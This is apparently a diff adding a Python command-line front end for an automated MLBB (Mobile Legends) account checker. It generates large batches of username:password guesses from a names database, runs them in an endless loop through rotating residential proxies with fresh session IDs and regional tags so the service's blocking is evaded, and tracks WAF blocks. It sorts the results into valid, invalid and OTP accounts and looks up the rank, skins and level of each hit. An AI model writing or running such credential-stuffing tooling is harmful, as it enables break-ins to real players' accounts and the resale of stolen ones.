@@ -1,0 +1,653 @@
+"""Native Windows/Linux interactive CLI proxy checker with Auto-Loop (no web/Induk/VPN)."""
+
+from __future__ import annotations
+
+import asyncio
+import contextlib
+import os
+import random
+import re
+import secrets
+import signal
+import sqlite3
+import sys
+import tempfile
+import threading
+import time
+from pathlib import Path
+from urllib.parse import quote, unquote, urlparse
+
+BASE_DIR = Path(__file__).resolve().parent
+if str(BASE_DIR) not in sys.path:
+    sys.path.insert(0, str(BASE_DIR))
+
+import old_browser_vpn as obv  # noqa: E402
+
+try:
+    from induk import gen_service as _gen_svc  # type: ignore
+except Exception:
+    _gen_svc = None
+
+_SESSION_PLACEHOLDER_RE = re.compile(
+    r"(?:\{(?:rand|random|sid|session)\}|<(?:sid|session)>|\[(?:rand|session)\])",
+    re.I,
+)
+_STICKY_SUFFIX_RE = re.compile(r"((?:^|[-_])(?:session|sessid|sid)[-_])[a-z0-9]+(?=$|[-_])", re.I)
+_SEA_PRIMARY = ("sg", "id", "my")
+_LOCAL_API_URL = "http://local-cli.invalid"
+_VALID_PROTOCOLS = ("auto", "http", "https", "socks5")
+
+
+def parse_proxy_line(raw: str, default_scheme: str = "http") -> str:
+    """Normalize arbitrary proxy formats into scheme://[user:pass@]host:port."""
+    s = (raw or "").strip().strip('"').strip("'")
+    if not s or s.startswith("#"):
+        return ""
+    s = re.split(r"\s+#", s, maxsplit=1)[0].strip()
+    if not s:
+        return ""
+    scheme_s = default_scheme if default_scheme in ("http", "https", "socks5", "socks5h") else "http"
+    if "://" in s:
+        try:
+            u = urlparse(s)
+            if u.scheme.lower() in ("http", "https", "socks5", "socks5h") and u.hostname and u.port:
+                return s
+        except Exception:
+            return ""
+        return ""
+    if "\t" in s:
+        s = s.replace("\t", ":")
+    if ":" not in s and "," in s:
+        s = s.replace(",", ":")
+    low_s = s.lower()
+    for pref in ("socks5h:", "socks5:", "https:", "http:"):
+        if low_s.startswith(pref):
+            scheme_s = pref[:-1]
+            s = s[len(pref):].strip()
+            break
+    if "@" in s and not s.startswith("["):
+        creds, hostpart = s.rsplit("@", 1)
+        hp = hostpart.split("/", 1)[0].rsplit(":", 1)
+        if len(hp) == 2 and hp[1].isdigit():
+            host, port = hp[0].strip(), int(hp[1])
+            up = creds.split(":", 1)
+            usr, pwd = up[0].strip(), (up[1].strip() if len(up) > 1 else "")
+            if host and 1 <= port <= 65535:
+                if usr or pwd:
+                    return f"{scheme_s}://{quote(usr, safe='{}')}:{quote(pwd, safe='{}')}@{host}:{port}"
+                return f"{scheme_s}://{host}:{port}"
+        return ""
+    parts = s.split(":", 3)
+    if len(parts) == 4 and parts[1].isdigit():
+        host, port, usr, pwd = parts[0].strip(), int(parts[1]), parts[2].strip(), parts[3].strip()
+        if host and 1 <= port <= 65535:
+            return f"{scheme_s}://{quote(usr, safe='{}')}:{quote(pwd, safe='{}')}@{host}:{port}"
+    if len(parts) == 4 and parts[3].isdigit() and not parts[1].isdigit():
+        usr, pwd, host, port = parts[0].strip(), parts[1].strip(), parts[2].strip(), int(parts[3])
+        if host and 1 <= port <= 65535:
+            return f"{scheme_s}://{quote(usr, safe='{}')}:{quote(pwd, safe='{}')}@{host}:{port}"
+    if len(parts) == 2 and parts[1].isdigit():
+        host, port = parts[0].strip(), int(parts[1])
+        if host and 1 <= port <= 65535:
+            return f"{scheme_s}://{host}:{port}"
+    return ""
+
+
+class LocalProxyPool:
+    """In-memory proxy slot minter, rotator, and thread-safe lookup dispatcher (no web server)."""
+
+    def __init__(self, proxies: list[str], protocol: str = "auto", region_mode: str = "all", lookup_enabled: bool = True):
+        if not proxies:
+            raise ValueError("Proxy list cannot be empty")
+        self.protocol = protocol if protocol in _VALID_PROTOCOLS else "auto"
+        def_s = self.protocol if self.protocol in ("http", "https", "socks5") else "http"
+        self.proxies = list(dict.fromkeys(u for x in proxies if (u := parse_proxy_line(x, def_s))))
+        if not self.proxies:
+            raise ValueError("Proxy list cannot be empty")
+        self.region_mode = "sea" if str(region_mode).lower() == "sea" else "all"
+        self.lookup_enabled = bool(lookup_enabled)
+        self._lock = threading.Lock()
+        self._rr = 0
+        self._cc_rr = 0
+        self._lk_rr = 0
+        self._dm = None
+        self._dm_init_err = ""
+
+    def mint(self, avoid: str = "") -> str:
+        with self._lock:
+            n_p = len(self.proxies)
+            idx = self._rr % n_p
+            if avoid and n_p > 1 and self.proxies[idx] == avoid:
+                idx = (idx + 1) % n_p
+            self._rr = (idx + 1) % max(1, n_p)
+            base = self.proxies[idx]
+            cc_pick = _SEA_PRIMARY[self._cc_rr % len(_SEA_PRIMARY)]
+            if self.region_mode == "sea":
+                self._cc_rr += 1
+        try:
+            p = urlparse(base)
+            host = (p.hostname or "").lower()
+            usr = unquote(p.username) if p.username is not None else ""
+            pwd = unquote(p.password) if p.password is not None else ""
+            sid = secrets.token_hex(4)
+
+            if usr and pwd and ("dataimpulse" in host or "__" in usr):
+                clean_u = re.sub(r"__s\.[a-z0-9]+", "", usr, flags=re.I)
+                return f"{p.scheme or 'http'}://{quote(clean_u, safe='')}__s.{sid}:{quote(pwd, safe='')}@{p.hostname}:{p.port}"
+
+            is_tprx = ("tprx." in host) or ("trueproxies" in host)
+            if usr and pwd and ("proxyrack" in host or is_tprx):
+                clean_u = re.sub(r"(?:-rotate(?=-|$)|-session-[a-z0-9]+)", "", usr, flags=re.I)
+                if not re.search(r"-country-[a-z0-9]+|-city-[a-z0-9_]+", clean_u, flags=re.I) and self.region_mode == "sea":
+                    cc = cc_pick.lower() if is_tprx else cc_pick.upper()
+                    clean_u = f"{clean_u}-country-{cc}"
+                scheme = (p.scheme or "http").lower()
+                port = p.port
+                if is_tprx and self.protocol != "auto":
+                    if self.protocol == "socks5":
+                        scheme = "socks5"
+                        if port in (8080, 8443):
+                            port = 1080
+                    elif self.protocol == "https":
+                        scheme = "https"
+                        if port in (1080, 8080):
+                            port = 8443
+                    elif self.protocol == "http":
+                        scheme = "http"
+                        if port in (1080, 8443):
+                            port = 8080
+                if port is None:
+                    port = 1080 if scheme in ("socks5", "socks5h") else (8443 if scheme == "https" else 8080)
+                return f"{scheme}://{quote(clean_u, safe='')}-session-{sid}:{quote(pwd, safe='')}@{p.hostname}:{port}"
+
+            new_u = _SESSION_PLACEHOLDER_RE.sub(sid, usr) if usr else ""
+            new_p = _SESSION_PLACEHOLDER_RE.sub(sid, pwd) if pwd else ""
+            if new_u and new_u == usr and _STICKY_SUFFIX_RE.search(new_u):
+                new_u = _STICKY_SUFFIX_RE.sub(rf"\g<1>{sid}", new_u, count=1)
+            if (new_u != usr) or (new_p != pwd):
+                scheme = (p.scheme or "http").lower()
+                port = p.port or (1080 if scheme in ("socks5", "socks5h") else (8443 if scheme == "https" else 8080))
+                h_fmt = f"[{p.hostname}]" if (p.hostname and ":" in p.hostname) else p.hostname
+                if new_u or new_p:
+                    return f"{scheme}://{quote(new_u, safe='')}:{quote(new_p, safe='')}@{h_fmt}:{port}"
+                return f"{scheme}://{h_fmt}:{port}"
+        except Exception:
+            pass
+        return base
+
+    def lookup_capable_proxies(self) -> list[str]:
+        out: list[str] = []
+        for raw in self.proxies:
+            try:
+                p = urlparse(raw)
+                if (p.scheme or "").lower() in ("http", "https", "socks5", "socks5h") and p.hostname and "dataimpulse" not in p.hostname.lower():
+                    out.append(raw)
+            except Exception:
+                continue
+        return out
+
+    def _get_dm(self):
+        if self._dm is not None or self._dm_init_err:
+            return self._dm
+        if not (obv.INFO_OK and obv.DeviceManager):
+            self._dm_init_err = obv.INFO_IMPORT_ERR or "info.py unavailable"
+            return None
+        try:
+            dev_path = obv.DEVICES_FILE if os.path.exists(obv.DEVICES_FILE) else str(BASE_DIR / "devices.txt")
+            self._dm = obv.DeviceManager(dev_path)
+            return self._dm
+        except Exception as e:
+            self._dm_init_err = str(e)
+            return None
+
+    def run_lookup_sync(self, guid: int, session: str, upas: str) -> dict | None:
+        if not self.lookup_enabled or not guid or not session:
+            return None
+        cands = self.lookup_capable_proxies()
+        if not cands:
+            return None
+        dm = self._get_dm()
+        if dm is None or obv.get_full_upas_info is None:
+            return None
+        with self._lock:
+            idx = self._lk_rr % len(cands)
+            self._lk_rr = (idx + 1) % len(cands)
+        px = self.mint() if self.proxies == cands else cands[idx]
+        if "dataimpulse" in px.lower():
+            px = cands[idx]
+        set_lk = getattr(obv, "set_lookup_proxy", None)
+        if set_lk is None:
+            with contextlib.suppress(Exception):
+                import info as _info_mod
+                set_lk = getattr(_info_mod, "set_lookup_proxy", None)
+        if set_lk is None:
+            return None
+        prev = set_lk(px)
+        try:
+            return obv.get_full_upas_info(int(guid), str(session), dm, str(upas))
+        except Exception:
+            return None
+        finally:
+            set_lk(prev)
+
+    async def handle_call(self, method: str, path: str, payload: dict | None) -> tuple[int, dict]:
+        p = (path or "").split("?", 1)[0]
+        if p == "/lease":
+            cnt = max(1, min(128, int((payload or {}).get("count") or 1)))
+            slots = [self.mint() for _ in range(cnt)]
+            return 200, {
+                "lease_id": "local-cli",
+                "proxies": slots,
+                "slot_modes": ["dataimpulse"] * len(slots),
+                "mode": "dataimpulse",
+                "metered": True,
+                "expires_at": time.time() + 3600.0,
+            }
+        if p == "/heartbeat":
+            return 200, {"ok": True, "mode": "dataimpulse", "expires_at": time.time() + 3600.0}
+        if p == "/rotate":
+            old_px = str((payload or {}).get("proxy") or "").strip()
+            return 200, {"ok": True, "proxy": self.mint(avoid=old_px), "expires_at": time.time() + 3600.0}
+        if p == "/release":
+            return 200, {"ok": True}
+        if p == "/api/v1/agent/lookup-valid":
+            pl = payload or {}
+            res = await asyncio.to_thread(
+                self.run_lookup_sync,
+                int(pl.get("guid") or 0),
+                str(pl.get("session") or ""),
+                str(pl.get("upas") or ""),
+            )
+            return 200, {"ok": True, "info_res": res}
+        return 404, {"ok": False, "error": f"unsupported local path {p}"}
+
+
+def generate_batch_file(
+    out_file: Path,
+    count: int,
+    *,
+    seen_db: Path,
+    countries: list[str] | None = None,
+    gender: str = "all",
+) -> int:
+    """Generate unique MLBB user:pass lines into out_file using names_db + SQLite dedup."""
+    names_db = next(
+        (
+            p
+            for p in (
+                BASE_DIR / "induk" / "names_db.json",
+                BASE_DIR / "names_db.json",
+                Path(__file__).resolve().parent / "induk" / "names_db.json",
+            )
+            if p.is_file()
+        ),
+        None,
+    )
+    if _gen_svc is not None and names_db is not None:
+        combos = _gen_svc.generate_combos(
+            count,
+            db_path=str(names_db),
+            seen_db=str(seen_db),
+            countries=countries or None,
+            gender=gender,
+        )
+    else:
+        names = obv.load_names()
+        combos = []
+        seen_db.parent.mkdir(parents=True, exist_ok=True)
+        with sqlite3.connect(str(seen_db)) as conn:
+            conn.execute("CREATE TABLE IF NOT EXISTS seen (u TEXT PRIMARY KEY)")
+            for _ in range(max(count * 12, 2000)):
+                if len(combos) >= count:
+                    break
+                u, pw = obv.random_username(names)
+                k = u.lower()
+                if conn.execute("INSERT OR IGNORE INTO seen(u) VALUES (?)", (k,)).rowcount:
+                    combos.append(f"{u}:{pw}")
+            conn.commit()
+    out_file.parent.mkdir(parents=True, exist_ok=True)
+    tmp_p = out_file.with_suffix(".tmp")
+    tmp_p.write_text("\n".join(combos) + ("\n" if combos else ""), encoding="utf-8")
+    os.replace(tmp_p, out_file)
+    return len(combos)
+
+
+def _unchecked_count(combo_file: Path, output_dir: Path) -> int:
+    if not combo_file.is_file():
+        return 0
+    prev_out = obv.OUTPUT_DIR
+    obv.OUTPUT_DIR = str(output_dir)
+    try:
+        combos = obv.load_combos(str(combo_file))
+        done = obv.load_done()
+        return sum(1 for u, pw in combos if obv._norm_combo_key(u, pw) not in done)
+    finally:
+        obv.OUTPUT_DIR = prev_out
+
+
+def _reset_obv_state_for_loop() -> None:
+    """Reset per-batch globals in old_browser_vpn cleanly before the next Auto-Loop batch."""
+    obv.stats.update({
+        "valid": 0, "invalid": 0, "otp": 0, "error": 0, "waf": 0,
+        "checked": 0, "total": 0, "start": 0.0, "waf_solved": 0, "waf_blocked": 0,
+        "proxy_ctx": 0,
+        "rank_mythic": 0, "rank_legend": 0, "rank_epic": 0, "rank_other": 0,
+        "peak_skins": 0, "peak_lvl": 0,
+        "proxy_label": "None", "workers": 0, "workers_total": 0, "status": "RUNNING", "exit_reason": "",
+        "bytes_used": 0, "bytes_tx": 0, "bytes_rx": 0, "proxy_mode": "dataimpulse", "lookup_pending": 0,
+    })
+    obv._PERF.reset()
+    obv._LIVE_LOGS.clear()
+    obv._TOP_HITS.clear()
+    obv._PROXY_LOAD.clear()
+    obv._PROXY_FAILS.clear()
+    obv._PROXY_WAF_STREAK.clear()
+    obv._LEASED_PROXIES_MEM.clear()
+    obv._METER_PROXY = None
+    obv._PROXY_BRIDGE = None
+    obv._ACTIVE_MAIN_TASK = None
+    obv._ACTIVE_MAIN_LOOP = None
+    if hasattr(obv, "_VPNPOOL_CFG") and isinstance(obv._VPNPOOL_CFG, dict):
+        obv._VPNPOOL_CFG["api_lease_id"] = ""
+        obv._VPNPOOL_CFG["started"] = False
+
+
+def _prompt_proxies(saved_file: Path) -> tuple[list[str], str, str]:
+    c_cyan, c_gold, c_red, c_gray, w = obv.c(obv.CYAN), obv.c(obv.GOLD), obv.c(obv.RED), obv.c(obv.GRAY), obv.W
+    default_proto = "auto"
+    if saved_file.is_file():
+        raw_saved = [ln.strip() for ln in saved_file.read_text(encoding="utf-8", errors="ignore").splitlines() if ln.strip()]
+        if raw_saved and obv.ask_yn(f"Pakai proxy tersimpan ({saved_file.name}, {len(raw_saved)} baris)?", default="y"):
+            proto = obv.ask("Protocol fallback untuk baris tanpa scheme (auto/http/https/socks5)", default_proto).strip().lower()
+            proto = proto if proto in _VALID_PROTOCOLS else "auto"
+            reg = obv.ask("Region auto-tag TrueProxies/ProxyRack (all/sea)", "all").strip().lower()
+            reg = "sea" if reg == "sea" else "all"
+            def_s = proto if proto in ("http", "https", "socks5") else "http"
+            parsed = [u for u in (parse_proxy_line(x, def_s) for x in raw_saved) if u]
+            if parsed:
+                return list(dict.fromkeys(parsed)), proto, reg
+            obv.p_out(f"  {c_red}[!] Proxy tersimpan tidak valid, silakan input ulang.{w}")
+
+    while True:
+        print(f"  {c_gray}Input Proxy: [1] Paste langsung (multi-baris)  [2] Load dari file .txt{w}")
+        mode = obv.ask("Pilih sumber proxy (1/2)", "1").strip()
+        raw_lines: list[str] = []
+        if mode == "2":
+            p_str = obv.ask("Path file proxy (.txt)", str(BASE_DIR / "proxies.txt")).strip()
+            p_obj = Path(p_str)
+            if not p_obj.is_absolute():
+                for cand in (BASE_DIR / p_str, Path.cwd() / p_str):
+                    if cand.is_file():
+                        p_obj = cand
+                        break
+            if not p_obj.is_file():
+                obv.p_out(f"  {c_red}[!] File tidak ditemukan: {p_obj}{w}")
+                continue
+            raw_lines = p_obj.read_text(encoding="utf-8", errors="ignore").splitlines()
+        else:
+            print(f"  {c_cyan}Paste proxy 1 per baris (support url, host:port:u:p, u:p@host:port, {{rand}}). Kosongkan baris + Enter untuk selesai:{w}")
+            eof_hit = False
+            while True:
+                try:
+                    ln = input("    proxy> ").strip()
+                except EOFError:
+                    eof_hit = True
+                    break
+                if not ln:
+                    if raw_lines:
+                        break
+                    obv.p_out(f"  {c_gold}[!] Minimal 1 proxy wajib diisi.{w}")
+                    continue
+                raw_lines.append(ln)
+            if eof_hit and not raw_lines:
+                raise EOFError("stdin EOF")
+
+        proto = obv.ask("Protocol fallback untuk baris tanpa scheme (auto/http/https/socks5)", default_proto).strip().lower()
+        proto = proto if proto in _VALID_PROTOCOLS else "auto"
+        reg = obv.ask("Region auto-tag TrueProxies/ProxyRack (all/sea)", "all").strip().lower()
+        reg = "sea" if reg == "sea" else "all"
+        def_s = proto if proto in ("http", "https", "socks5") else "http"
+        parsed = list(dict.fromkeys(u for u in (parse_proxy_line(x, def_s) for x in raw_lines) if u))
+        if not parsed:
+            obv.p_out(f"  {c_red}[!] Tidak ada baris proxy yang valid. Coba lagi.{w}")
+            continue
+        saved_file.write_text("\n".join(raw_lines) + "\n", encoding="utf-8")
+        return parsed, proto, reg
+
+
+def _prompt_config() -> dict:
+    if obv._IS_TTY:
+        os.system("cls" if os.name == "nt" else "clear")
+    obv._print_box(
+        "",
+        [
+            f"  {obv.c(obv.WHITE)}{obv.BD}* MLBB CLI PROXY CHECKER + AUTO-LOOP *{obv.W}",
+            f"  {obv.c(obv.GRAY)}Platform: {obv._PLAT['tag']} ({obv._PLAT['arch']}) · Proxy-Only · Native CLI · No Web{obv.W}",
+        ],
+        bc=obv.CYAN,
+    )
+
+    proxies, proto, region = _prompt_proxies(BASE_DIR / ".cli_proxies.txt")
+
+    print(f"  {obv.c(obv.GRAY)}Mode Combo: [1] Auto-Loop Generator  [2] File Combo (.txt)  [3] File Combo -> lanjut Auto-Loop{obv.W}")
+    c_mode = obv.ask("Pilih mode combo (1-3)", "1").strip()
+    if c_mode not in ("1", "2", "3"):
+        c_mode = "1"
+
+    combo_file = ""
+    if c_mode in ("2", "3"):
+        in_dir = BASE_DIR / "input"
+        def_c = ""
+        if in_dir.is_dir():
+            cands = [f for f in in_dir.iterdir() if f.is_file() and "prox" not in f.name.lower() and not f.name.startswith(".")]
+            if cands:
+                def_c = str(max(cands, key=lambda x: x.stat().st_mtime))
+        while True:
+            combo_file = obv.ask("Path file combo (.txt)", def_c or str(BASE_DIR / "combo.txt")).strip().strip('"').strip("'")
+            if combo_file and not os.path.isabs(combo_file):
+                for cand in (Path.cwd() / combo_file, in_dir / combo_file, BASE_DIR / combo_file):
+                    if cand.is_file():
+                        combo_file = str(cand)
+                        break
+            if combo_file and os.path.isfile(combo_file):
+                break
+            print(f"  {obv.c(obv.RED)}[!] File tidak ditemukan: {combo_file or '(kosong)'}{obv.W}")
+
+    batch_size = 10000
+    countries: list[str] = []
+    gender = "all"
+    if c_mode in ("1", "3"):
+        bs_raw = obv.ask("Jumlah akun per batch Auto-Loop", "10000").strip()
+        if bs_raw.isdigit():
+            batch_size = max(100, min(200000, int(bs_raw)))
+        cc_raw = obv.ask("Filter negara nama (all atau ID,MY,PH,TH,VN,SG)", "all").strip()
+        if cc_raw.lower() not in ("", "all"):
+            countries = [x.strip().upper() for x in cc_raw.split(",") if x.strip()]
+        g_raw = obv.ask("Gender nama (all/male/female)", "all").strip().lower()
+        gender = g_raw if g_raw in ("all", "male", "female") else "all"
+
+    def_out = str(BASE_DIR / "output" / "auto_loop") if c_mode == "1" else ""
+    out_dir = obv.ask("Output folder (kosong = otomatis)", def_out).strip()
+
+    workers = obv.ask("Workers (1-30 / auto)", "auto").strip().lower() or "auto"
+    tabs = obv.ask("Tabs per context (1-6 / auto)", "2").strip().lower() or "2"
+    browsers = obv.ask("Browser processes (1-8 / auto)", "auto").strip().lower() or "auto"
+    headless = obv.ask_yn("Headless mode? (sembunyikan browser)", default="y")
+
+    pool_probe = LocalProxyPool(proxies, proto, region)
+    lookup = False
+    if pool_probe.lookup_capable_proxies() and obv.INFO_OK:
+        lookup = obv.ask_yn("Lookup detail akun VALID lewat proxy?", default="y")
+    elif not pool_probe.lookup_capable_proxies():
+        obv.p_out(f"  {obv.c(obv.GOLD)}[*] Info lookup dilewati otomatis (hanya DataImpulse di pool).{obv.W}")
+
+    return {
+        "proxies": proxies,
+        "protocol": proto,
+        "region_mode": region,
+        "combo_mode": c_mode,
+        "combo_file": combo_file,
+        "batch_size": batch_size,
+        "countries": countries,
+        "gender": gender,
+        "out_dir": out_dir,
+        "workers": workers,
+        "tabs": tabs,
+        "browsers": browsers,
+        "headless": headless,
+        "lookup": lookup,
+    }
+
+
+def _install_local_hooks(pool: LocalProxyPool) -> None:
+    """Route all broker/lookup calls in old_browser_vpn to in-process LocalProxyPool (no web/Induk)."""
+    for env_k in ("INDUK_URL", "AGENT_TOKEN", "UFASPROXY_URL", "UFASPROXY_TOKEN"):
+        os.environ.pop(env_k, None)
+
+    obv._load_gw_env = lambda *_a, **_kw: {}
+    obv._induk_lookup_cfg = (lambda: (_LOCAL_API_URL, "local")) if pool.lookup_enabled else (lambda: ("", ""))
+
+    async def _local_gw_api_call(_base_url, _token, method, path, payload=None, timeout_s=12.0):
+        return await pool.handle_call(method, path, payload)
+
+    def _local_gw_api_call_sync(_url, _token, method, path, payload=None, timeout_s=45.0):
+        # _emergency_cleanup() hits /release synchronously at exit; handle locally without DNS/HTTP.
+        if path == "/release":
+            return 200, {"ok": True}
+        return 404, {"error": f"unsupported local path: {method} {path}"}
+
+    obv._gw_api_call = _local_gw_api_call
+    obv._gw_api_call_sync = _local_gw_api_call_sync
+
+
+def _build_obv_argv(combo_path: str, cfg: dict, status_json_path: Path, out_override: str = "") -> list[str]:
+    argv = [
+        "cli_proxy.py",
+        combo_path,
+        "--no-prompt",
+        "--vpn-api-url", _LOCAL_API_URL,
+        "--vpn-api-token", "local",
+        "--workers", str(cfg["workers"]),
+        "--status-json", str(status_json_path),
+    ]
+    t = str(cfg.get("tabs") or "").strip().lower()
+    if t.isdigit() and 1 <= int(t) <= 6:
+        argv.extend(["--tabs", t])
+    b = str(cfg.get("browsers") or "").strip().lower()
+    if b.isdigit() and 1 <= int(b) <= 8:
+        argv.extend(["--browsers", b])
+    argv.append("--headless" if cfg.get("headless", True) else "--no-headless")
+    out_val = out_override or cfg.get("out_dir") or ""
+    if out_val:
+        argv.extend(["--out", out_val])
+    return argv
+
+
+async def run_cli_session(cfg: dict) -> None:
+    pool = LocalProxyPool(
+        cfg["proxies"],
+        protocol=cfg["protocol"],
+        region_mode=cfg["region_mode"],
+        lookup_enabled=bool(cfg.get("lookup", False)),
+    )
+    prev_hooks = (obv._load_gw_env, obv._induk_lookup_cfg, obv._gw_api_call, obv._gw_api_call_sync)
+    _install_local_hooks(pool)
+
+    seen_db = BASE_DIR / ".cli_seen.db"
+    loop_batch_file = BASE_DIR / ".cli_loop_batch.txt"
+    status_file = Path(tempfile.gettempdir()) / f"cli_proxy_status_{os.getpid()}.json"
+    c_mode = cfg["combo_mode"]
+
+    async def _run_batch(c_path: str, out_ovr: str = "") -> str:
+        _reset_obv_state_for_loop()
+        sys.argv = _build_obv_argv(c_path, cfg, status_file, out_override=out_ovr)
+        await obv.async_main()
+        return str(obv.stats.get("status") or "")
+
+    try:
+        if c_mode in ("2", "3"):
+            if not cfg["combo_file"] or not os.path.isfile(cfg["combo_file"]):
+                obv.p_out(f"{obv.c(obv.RED)}[!] File combo tidak ditemukan: {cfg['combo_file']}{obv.W}")
+                return
+            st = await _run_batch(cfg["combo_file"])
+            if c_mode == "2" or st in ("ABORTED", "VPN_LEASE_LOST", "QUOTA_EXCEEDED", "STOPPED"):
+                return
+
+        out_loop_dir = Path(cfg["out_dir"] or str(BASE_DIR / "output" / "auto_loop"))
+        loop_idx = 0
+        while True:
+            loop_idx += 1
+            rem = _unchecked_count(loop_batch_file, out_loop_dir)
+            if rem > 0:
+                obv.p_out(f"\n{obv.c(obv.CYAN)}[*] Auto-Loop #{loop_idx}: melanjutkan {rem:,} akun tersisa di {loop_batch_file.name}...{obv.W}")
+            else:
+                gen_n = generate_batch_file(
+                    loop_batch_file,
+                    int(cfg["batch_size"]),
+                    seen_db=seen_db,
+                    countries=cfg["countries"] or None,
+                    gender=cfg["gender"],
+                )
+                if gen_n <= 0:
+                    obv.p_out(f"{obv.c(obv.GOLD)}[!] Generator kehabisan kombinasi baru di {seen_db.name}.{obv.W}")
+                    break
+                obv.p_out(f"\n{obv.c(obv.GREEN)}[*] Auto-Loop #{loop_idx}: generated {gen_n:,} akun baru -> mulai cek...{obv.W}")
+
+            st = await _run_batch(str(loop_batch_file), out_ovr=str(out_loop_dir))
+            if st in ("ABORTED", "VPN_LEASE_LOST", "QUOTA_EXCEEDED", "STOPPED"):
+                obv.p_out(f"{obv.c(obv.GOLD)}[!] Auto-Loop berhenti karena status={st}.{obv.W}")
+                break
+            await asyncio.sleep(2.0)
+    finally:
+        with contextlib.suppress(OSError):
+            status_file.unlink()
+        obv._emergency_cleanup()
+        obv._load_gw_env, obv._induk_lookup_cfg, obv._gw_api_call, obv._gw_api_call_sync = prev_hooks
+
+
+def _run_selftest() -> None:
+    assert parse_proxy_line("userA:passA@gate.example.com:7000 # note") == "http://userA:passA@gate.example.com:7000"
+    assert parse_proxy_line("1.2.3.4:1080:u1:p1", default_scheme="socks5") == "socks5://u1:p1@1.2.3.4:1080"
+    assert parse_proxy_line("u2:p2:5.6.7.8:8080") == "http://u2:p2@5.6.7.8:8080"
+    assert parse_proxy_line("10.0.0.5:3128") == "http://10.0.0.5:3128"
+
+    pool = LocalProxyPool([
+        "http://u-session-{rand}:p@gw.example.com:8080",
+        "socks5://1.1.1.1:1080",
+    ])
+    m1 = pool.mint()
+    assert m1.startswith("http://u-session-") and "{rand}" not in m1
+    m2 = pool.mint()
+    assert m2 == "socks5://1.1.1.1:1080"
+    assert pool.mint(avoid=m2) != m2
+
+    async def _check_async():
+        sc, d = await pool.handle_call("POST", "/lease", {"count": 2})
+        assert sc == 200 and d["mode"] == "dataimpulse" and len(d["proxies"]) == 2
+        sc_r, d_r = await pool.handle_call("POST", "/rotate", {"proxy": "socks5://1.1.1.1:1080"})
+        assert sc_r == 200 and d_r["proxy"] != "socks5://1.1.1.1:1080"
+
+    asyncio.run(_check_async())
+    with tempfile.TemporaryDirectory() as td:
+        td_p = Path(td)
+        out_f = td_p / "batch.txt"
+        n = generate_batch_file(out_f, 5, seen_db=td_p / "seen.db")
+        assert n == 5 and len(out_f.read_text(encoding="utf-8").splitlines()) == 5
+    print("[✓] cli_proxy self-test passed!")
+
+
+def main() -> None:
+    if "--selftest" in sys.argv:
+        _run_selftest()
+        return
+    try:
+        cfg = _prompt_config()
+        asyncio.run(run_cli_session(cfg))
+    except (KeyboardInterrupt, asyncio.CancelledError, EOFError):
+        print(f"\n{obv.c(obv.GOLD)}Stopped by user.{obv.W}")
+    finally:
+        obv._emergency_cleanup()
+
+
+if __name__ == "__main__":
+    main()
